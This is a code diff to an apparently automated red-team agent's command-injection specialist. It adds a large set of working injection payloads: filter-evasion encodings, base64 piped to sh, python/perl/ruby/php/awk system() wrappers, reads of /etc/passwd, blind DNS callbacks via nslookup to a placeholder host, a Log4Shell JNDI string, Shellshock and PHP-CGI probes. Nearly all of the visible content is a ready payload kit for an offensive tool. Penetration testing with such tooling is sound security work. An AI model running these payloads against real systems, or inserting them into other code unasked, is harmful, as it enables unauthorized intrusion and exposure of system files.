@@ -14,6 +14,7 @@ from typing import Optional
 from agents.red_team.specialist_base import (
     SpecialistAgent, AttackContext, SpecialistResult, Payload
 )
+from engine.exploit_taxonomy import get_curriculum, get_all_payloads
 
 
 class CMDiSpecialist(SpecialistAgent):
@@ -21,25 +22,28 @@ class CMDiSpecialist(SpecialistAgent):
     SPECIALIST_NAME = 'Command Injection'
     ATTACK_CLASS = 'command_injection'
 
-    AVAILABLE_ACTIONS = [
-        'semicolon_inject',     # ; id
-        'pipe_inject',          # | id
-        'double_pipe',          # || id
-        'ampersand_inject',     # & id
-        'double_ampersand',     # && id
-        'backtick_inject',      # `id`
-        'dollar_paren',         # $(id)
-        'newline_inject',       # %0aid
-        'crlf_inject',          # %0d%0aid
-        'env_var_inject',       # ${IFS} based
-        'wildcard_inject',      # /bin/i?  /bin/[i]d
-        'concatenation',        # i''d  i""d
-        'hex_encode',           # $'\x69\x64'
-        'base64_wrap',          # echo aWQ=|base64 -d|sh
-        'probe_filter',         # detect what chars are blocked
+    # Pull techniques from master taxonomy
+    _TAXONOMY = get_curriculum('cmdi', max_difficulty=5)
+    AVAILABLE_ACTIONS = [t.id.split('.')[-1] + '_' + t.category for t in _TAXONOMY] + [
+        'semicolon_inject', 'pipe_inject', 'double_pipe',
+        'ampersand_inject', 'double_ampersand', 'backtick_inject',
+        'dollar_paren', 'newline_inject', 'crlf_inject',
+        'env_var_inject', 'wildcard_inject', 'concatenation',
+        'hex_encode', 'base64_wrap', 'probe_filter',
+        # New from taxonomy
+        'octal_encode', 'double_url_encode', 'unicode_encode',
+        'python_wrapper', 'perl_wrapper', 'ruby_wrapper',
+        'php_wrapper', 'awk_wrapper', 'find_exec',
+        'brace_expand', 'char_class', 'ifs_tab',
+        'quote_concat', 'backslash_concat', 'var_concat',
+        'sleep_blind', 'dns_blind',
+        'win_cmd', 'win_powershell',
+        'log4shell', 'shellshock', 'php_cgi_inject',
     ]
+    # Deduplicate
+    AVAILABLE_ACTIONS = list(dict.fromkeys(AVAILABLE_ACTIONS))
 
-    SEED_PAYLOADS = [
+    SEED_PAYLOADS = get_all_payloads('cmdi')[:50] or [
         'id', '; id', '| id', '$(id)', '`id`', '\nid', '%0aid',
         '|| id', '& id', '&& id', '; sleep 5', '| sleep 5',
     ]
@@ -60,6 +64,29 @@ class CMDiSpecialist(SpecialistAgent):
         'hex_encode': "$'\\x69\\x64'",
         'base64_wrap': 'echo aWQ=|base64 -d|sh',
         'probe_filter': 'aaa',
+        # Extended from taxonomy
+        'octal_encode': "$(printf '\\151\\144')",
+        'double_url_encode': '%2569%2564',
+        'unicode_encode': '\\uff1b id',
+        'python_wrapper': "python3 -c \"__import__('os').system('id')\"",
+        'perl_wrapper': 'perl -e \'system("id")\'',
+        'ruby_wrapper': 'ruby -e \'system("id")\'',
+        'php_wrapper': 'php -r \'system("id");\'',
+        'awk_wrapper': 'awk \'BEGIN{system("id")}\'',
+        'find_exec': 'find / -name passwd -exec cat {} \\;',
+        'brace_expand': '{id,}',
+        'char_class': '/bin/[i]d',
+        'ifs_tab': 'cat%09/etc/passwd',
+        'quote_concat': "w'h'o'a'm'i",
+        'backslash_concat': 'c\\at /etc/passwd',
+        'var_concat': 'a=i;b=d;$a$b',
+        'sleep_blind': '; sleep 5',
+        'dns_blind': '; nslookup CALLBACK',
+        'win_cmd': '& whoami',
+        'win_powershell': '; powershell -c "whoami"',
+        'log4shell': '${jndi:ldap://CALLBACK/a}',
+        'shellshock': '() { :; }; echo; /bin/id',
+        'php_cgi_inject': '?-s',
     }
 
     def get_specialist_state_key(self, ctx: AttackContext) -> str:
